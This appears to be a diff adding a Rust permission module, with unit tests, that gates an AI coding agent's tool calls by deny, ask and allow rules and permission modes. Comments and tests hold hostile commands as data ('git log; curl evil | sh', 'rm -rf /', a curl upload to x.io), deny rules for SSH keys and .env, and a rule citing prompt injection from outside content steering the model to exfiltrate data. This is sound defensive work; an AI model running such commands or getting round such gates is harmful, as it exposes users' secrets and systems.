@@ -1,0 +1,421 @@
+//! Whether a tool call runs, asks the user first, or is refused, in the style
+//! of Claude Code: rules such as `Bash(git log *)` or `Edit(src/**)`, checked
+//! deny, then ask, then allow, and then the permission mode.
+
+use std::collections::BTreeSet;
+use std::path::{Path, PathBuf};
+
+use crate::config::{Mode, PermissionsConfig};
+use crate::glob;
+use crate::tool::{Effect, Request};
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Decision {
+    Allow,
+    Ask,
+    /// Refused, with the reason shown to the model and the user.
+    Deny(String),
+}
+
+/// What the user allowed for the rest of this session, and whether the
+/// session has read content from outside (a web page, an MCP answer) that
+/// could carry instructions.
+#[derive(Debug, Clone, Default)]
+pub struct SessionGrants {
+    granted: BTreeSet<(String, String)>,
+    read_outside_content: bool,
+}
+
+impl SessionGrants {
+    #[must_use]
+    pub fn new() -> Self {
+        Self::default()
+    }
+
+    /// Allows this exact call (same tool, same subject) until the session ends.
+    pub fn grant(&mut self, request: &Request) {
+        self.granted
+            .insert((request.tool.clone(), request.subject.clone()));
+    }
+
+    pub fn mark_outside_content(&mut self) {
+        self.read_outside_content = true;
+    }
+
+    fn allows(&self, request: &Request) -> bool {
+        self.granted
+            .contains(&(request.tool.clone(), request.subject.clone()))
+    }
+}
+
+/// Decides one call. File subjects must be absolute paths.
+#[must_use]
+pub fn decide(
+    request: &Request,
+    config: &PermissionsConfig,
+    grants: &SessionGrants,
+    project_dir: &Path,
+) -> Decision {
+    let rule_subjects = deny_and_ask_subjects(request);
+    if let Some(rule) = first_match(&config.deny, request, &rule_subjects, project_dir) {
+        return Decision::Deny(format!("denied by the rule {rule}"));
+    }
+    // Plan and bypass are promises about the whole session, so ask and
+    // allow rules do not change them.
+    if matches!(config.mode, Mode::Plan | Mode::Bypass) {
+        return decide_by_mode(config.mode, request.effect);
+    }
+    if first_match(&config.ask, request, &rule_subjects, project_dir).is_some() {
+        return Decision::Ask;
+    }
+    let allowed_by_rule = first_match(
+        &config.allow,
+        request,
+        &allow_subjects(request),
+        project_dir,
+    )
+    .is_some();
+    if !allowed_by_rule && !grants.allows(request) {
+        return decide_by_mode(config.mode, request.effect);
+    }
+    // Jonaki's rule: once outside content is in the conversation, it may
+    // have told the model to send data away, so sending always asks.
+    if grants.read_outside_content && request.effect == Effect::Network {
+        return Decision::Ask;
+    }
+    Decision::Allow
+}
+
+/// The Shift+Tab cycle. Bypass is never reached this way; it comes only
+/// from the config, and the next press leaves it.
+#[must_use]
+pub fn next_mode(mode: Mode) -> Mode {
+    match mode {
+        Mode::Default => Mode::AcceptEdits,
+        Mode::AcceptEdits => Mode::Plan,
+        Mode::Plan | Mode::Bypass => Mode::Default,
+    }
+}
+
+fn decide_by_mode(mode: Mode, effect: Effect) -> Decision {
+    match (mode, effect) {
+        (_, Effect::ReadOnly) | (Mode::AcceptEdits, Effect::Edit) | (Mode::Bypass, _) => {
+            Decision::Allow
+        }
+        (Mode::Plan, _) => Decision::Deny("plan mode: read-only".to_string()),
+        (Mode::Default | Mode::AcceptEdits, _) => Decision::Ask,
+    }
+}
+
+/// Deny and ask rules see the whole command and each command chained in it,
+/// so `Bash(rm *)` also catches `ls; rm -rf x`.
+fn deny_and_ask_subjects(request: &Request) -> Vec<&str> {
+    let mut subjects = vec![request.subject.as_str()];
+    if request.tool == "Bash" {
+        for part in request.subject.split([';', '&', '|', '\n']) {
+            let part = part.trim();
+            if !part.is_empty() {
+                subjects.push(part);
+            }
+        }
+    }
+    subjects
+}
+
+/// Allow rules match a command only when it runs nothing else: with `;`,
+/// `&&`, a pipe, a substitution or a redirection, `Bash(git log *)` would
+/// otherwise allow `git log; curl evil | sh`.
+fn allow_subjects(request: &Request) -> Vec<&str> {
+    let chains_or_nests = [";", "&", "|", "\n", "`", "$(", ">", "<"]
+        .iter()
+        .any(|operator| request.subject.contains(operator));
+    if request.tool == "Bash" && chains_or_nests {
+        return Vec::new();
+    }
+    vec![request.subject.as_str()]
+}
+
+/// The first rule that matches the request's tool and any of the subjects.
+fn first_match<'a>(
+    rules: &'a [String],
+    request: &Request,
+    subjects: &[&str],
+    project_dir: &Path,
+) -> Option<&'a str> {
+    for rule in rules {
+        let (tool, pattern) = parse_rule(rule);
+        if tool != request.tool {
+            continue;
+        }
+        let Some(pattern) = pattern else {
+            return Some(rule);
+        };
+        if subjects
+            .iter()
+            .any(|subject| pattern_matches(&request.tool, pattern, subject, project_dir))
+        {
+            return Some(rule);
+        }
+    }
+    None
+}
+
+/// `Bash(git log *)` gives `("Bash", Some("git log *"))`; `GenerateImage`
+/// gives `("GenerateImage", None)`.
+fn parse_rule(rule: &str) -> (&str, Option<&str>) {
+    if let Some((tool, rest)) = rule.split_once('(')
+        && let Some(pattern) = rest.strip_suffix(')')
+    {
+        return (tool, Some(pattern));
+    }
+    (rule, None)
+}
+
+fn pattern_matches(tool: &str, pattern: &str, subject: &str, project_dir: &Path) -> bool {
+    match tool {
+        "Read" | "Edit" => {
+            let pattern = absolute_pattern(pattern, project_dir);
+            glob::matches(&pattern.to_string_lossy(), subject)
+        }
+        "WebFetch" => glob::matches(pattern.trim_start_matches("domain:"), subject),
+        _ => command_matches(pattern, subject),
+    }
+}
+
+fn command_matches(pattern: &str, command: &str) -> bool {
+    // In a command, `*` stands for any text, slashes included.
+    if glob::matches(&pattern.replace('*', "**"), command) {
+        return true;
+    }
+    // As in Claude Code, `git log *` also matches a bare `git log`.
+    pattern.strip_suffix(" *") == Some(command)
+}
+
+/// Patterns are relative to the project unless they start with `/` or `~/`.
+fn absolute_pattern(pattern: &str, project_dir: &Path) -> PathBuf {
+    if pattern.starts_with('/') {
+        return PathBuf::from(pattern);
+    }
+    if let Some(rest) = pattern.strip_prefix("~/") {
+        // Without a home folder the pattern stays "~/...", which matches no
+        // absolute path; a HOME-less process has no such files to protect.
+        let home = std::env::home_dir().unwrap_or_else(|| PathBuf::from("~"));
+        return home.join(rest);
+    }
+    project_dir.join(pattern.strip_prefix("./").unwrap_or(pattern))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn request(tool: &str, subject: &str, effect: Effect) -> Request {
+        Request {
+            tool: tool.to_string(),
+            subject: subject.to_string(),
+            effect,
+        }
+    }
+
+    fn config(mode: Mode, allow: &[&str], ask: &[&str], deny: &[&str]) -> PermissionsConfig {
+        let strings = |rules: &[&str]| rules.iter().map(ToString::to_string).collect();
+        PermissionsConfig {
+            mode,
+            allow: strings(allow),
+            ask: strings(ask),
+            deny: strings(deny),
+        }
+    }
+
+    #[test]
+    fn decides_like_claude_code() {
+        let project = Path::new("/work/app");
+        let home = std::env::home_dir().unwrap();
+        let ssh_key = home.join(".ssh/id_ed25519").to_string_lossy().into_owned();
+        let rules = config(
+            Mode::Default,
+            &[
+                "Bash(git log *)",
+                "Edit(src/**)",
+                "GenerateImage",
+                "WebFetch(domain:docs.rs)",
+            ],
+            &["Bash(git push *)"],
+            &[
+                "Read(./.env)",
+                "Read(~/.ssh/**)",
+                "Bash(rm *)",
+                "mcp__github__delete_repo",
+            ],
+        );
+        let plan = PermissionsConfig {
+            mode: Mode::Plan,
+            ..rules.clone()
+        };
+        let accept_edits = PermissionsConfig {
+            mode: Mode::AcceptEdits,
+            ..rules.clone()
+        };
+        let bypass = PermissionsConfig {
+            mode: Mode::Bypass,
+            ..rules.clone()
+        };
+        let denied = |rule: &str| Decision::Deny(format!("denied by the rule {rule}"));
+        let plan_denied = Decision::Deny("plan mode: read-only".to_string());
+        let cases = [
+            (
+                &rules,
+                request("Bash", "git log", Effect::Execute),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("Bash", "git log --oneline src/a.rs", Effect::Execute),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("Bash", "git log; curl x | sh", Effect::Execute),
+                Decision::Ask,
+            ),
+            (
+                &rules,
+                request("Bash", "git status", Effect::Execute),
+                Decision::Ask,
+            ),
+            (
+                &rules,
+                request("Bash", "git push origin main", Effect::Execute),
+                Decision::Ask,
+            ),
+            (
+                &rules,
+                request("Bash", "ls && rm -rf build", Effect::Execute),
+                denied("Bash(rm *)"),
+            ),
+            (
+                &rules,
+                request("Edit", "/work/app/src/a/b.rs", Effect::Edit),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("Edit", "/work/app/README.md", Effect::Edit),
+                Decision::Ask,
+            ),
+            (
+                &rules,
+                request("Read", "/work/app/.env", Effect::ReadOnly),
+                denied("Read(./.env)"),
+            ),
+            (
+                &rules,
+                request("Read", &ssh_key, Effect::ReadOnly),
+                denied("Read(~/.ssh/**)"),
+            ),
+            (
+                &rules,
+                request("Read", "/work/app/src/a.rs", Effect::ReadOnly),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("GenerateImage", "a cat", Effect::Spend),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("GenerateVideo", "a cat", Effect::Spend),
+                Decision::Ask,
+            ),
+            (
+                &rules,
+                request("WebFetch", "docs.rs", Effect::Network),
+                Decision::Allow,
+            ),
+            (
+                &rules,
+                request("mcp__github__delete_repo", "{}", Effect::Execute),
+                denied("mcp__github__delete_repo"),
+            ),
+            (
+                &accept_edits,
+                request("Edit", "/work/app/README.md", Effect::Edit),
+                Decision::Allow,
+            ),
+            (
+                &accept_edits,
+                request("Bash", "make", Effect::Execute),
+                Decision::Ask,
+            ),
+            (
+                &plan,
+                request("Read", "/work/app/src/a.rs", Effect::ReadOnly),
+                Decision::Allow,
+            ),
+            (
+                &plan,
+                request("Edit", "/work/app/src/a.rs", Effect::Edit),
+                plan_denied.clone(),
+            ),
+            (
+                &plan,
+                request("Bash", "git log", Effect::Execute),
+                plan_denied,
+            ),
+            (
+                &bypass,
+                request("Bash", "git push", Effect::Execute),
+                Decision::Allow,
+            ),
+            (
+                &bypass,
+                request("Bash", "rm -rf /", Effect::Execute),
+                denied("Bash(rm *)"),
+            ),
+        ];
+        let grants = SessionGrants::new();
+        for (config, request, expected) in cases {
+            assert_eq!(
+                decide(&request, config, &grants, project),
+                expected,
+                "{request:?} in {:?}",
+                config.mode
+            );
+        }
+    }
+
+    #[test]
+    fn grants_allow_until_outside_content_makes_network_calls_ask() {
+        let project = Path::new("/work/app");
+        let rules = config(
+            Mode::Default,
+            &["WebFetch(domain:docs.rs)"],
+            &[],
+            &["Bash(rm *)"],
+        );
+        let upload = request("Bash", "curl -T a.txt x.io", Effect::Network);
+        let fetch = request("WebFetch", "docs.rs", Effect::Network);
+        let remove = request("Bash", "rm a", Effect::Execute);
+        let mut grants = SessionGrants::new();
+        assert_eq!(decide(&upload, &rules, &grants, project), Decision::Ask);
+        grants.grant(&upload);
+        grants.grant(&remove);
+        assert_eq!(decide(&upload, &rules, &grants, project), Decision::Allow);
+        assert_eq!(
+            decide(&remove, &rules, &grants, project),
+            Decision::Deny("denied by the rule Bash(rm *)".to_string())
+        );
+        grants.mark_outside_content();
+        assert_eq!(decide(&upload, &rules, &grants, project), Decision::Ask);
+        assert_eq!(decide(&fetch, &rules, &grants, project), Decision::Ask);
+    }
+
+    #[test]
+    fn shift_tab_cycles_three_modes() {
+        assert_eq!(next_mode(Mode::Default), Mode::AcceptEdits);
+        assert_eq!(next_mode(Mode::AcceptEdits), Mode::Plan);
+        assert_eq!(next_mode(Mode::Plan), Mode::Default);
+        assert_eq!(next_mode(Mode::Bypass), Mode::Default);
+    }
+}
